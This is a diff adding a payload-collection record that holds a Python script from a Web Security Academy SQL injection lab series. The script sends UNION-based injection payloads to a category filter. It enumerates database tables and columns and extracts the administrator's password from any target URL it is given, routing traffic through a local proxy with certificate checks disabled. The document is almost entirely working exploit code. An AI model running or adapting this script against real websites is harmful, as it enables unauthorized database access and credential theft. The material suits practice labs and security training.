@@ -1,0 +1,19 @@
+id: wsa/sql-injection/lab-09/sqli-lab-09.py
+title: sqli-lab-09.py
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-09/sqli-lab-09.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/sql-injection/lab-09/sqli-lab-09.py
+source_license: GPL-3.0-or-later
+upstream_hash: 66bc1adc8ea613f96a080204206d1ed154df3baea5610ed16191f3bd0c63e824
+ingest_hash: 2e751b4ce267ad63f67228be4763199483374ee88a7ef8e2bb6e4f4fa9e41b9d
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# sqli-lab-09.py\n\n```python\nimport requests\nimport sys\nimport urllib3 \nfrom bs4 import BeautifulSoup\nimport re\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef perform_request(url, sql_payload):\n    path = '/filter?category=Accessories'\n    r = requests.get(url + path + sql_payload, verify=False, proxies=proxies)\n    return r.text\n\n\ndef sqli_users_table(url):\n    sql_payload = \"' UNION SELECT table_name, NULL FROM information_schema.tables--\"\n    res = perform_request(url, sql_payload)\n    soup = BeautifulSoup(res, 'html.parser')\n    users_table = soup.find(text=re.compile('.*users.*'))\n    if users_table:\n        return users_table\n    else:\n        return False\n\ndef sqli_users_columns(url, users_table):\n    sql_payload = \"' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name = '%s'--\" % users_table\n    res = perform_request(url, sql_payload)\n    soup = BeautifulSoup(res, 'html.parser')\n    username_column = soup.find(text=re.compile('.*username.*'))\n    password_column = soup.find(text=re.compile('.*password.*'))\n    return username_column, password_column\n\ndef sqli_administrator_cred(url, users_table, username_column, password_column):\n    sql_payload = \"' UNION select %s, %s from %s--\" %(username_column, password_column, users_table)\n    res = perform_request(url, sql_payload)\n    soup = BeautifulSoup(res, 'html.parser')\n    admin_password = soup.body.find(text=\"administrator\").parent.findNext('td').contents[0]\n    return admin_password\n\nif __name__ == \"__main__\":\n    try:\n        url = sys.argv[1].strip()\n    except IndexError:\n        print(\"[-] Usage: %s <url>\" % sys.argv[0])\n        print(\"[-] Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n\n    print(\"Looking for a users table...\")\n    users_table = sqli_users_table(url)\n    if users_table:\n        print(\"Found the users table name: %s\" % users_table)\n        # step #5\n        username_column, password_column = sqli_users_columns(url, users_table)\n        if username_column and password_column:\n            print(\"Found the username column name: %s\" % username_column)\n            print(\"Found the password column name: %s\" % password_column)\n\n            # step #6\n            admin_password = sqli_administrator_cred(url, users_table, username_column, password_column)\n            if admin_password:\n                print(\"[+] The administrator password is: %s \" % admin_password)\n            else:\n                print(\"[-] Did not find the administrator password.\")\n        else:\n            print(\"Did not find the username and/or the password columns.\")\n\n    else:\n        print(\"Did not find a users table.\")\n```"
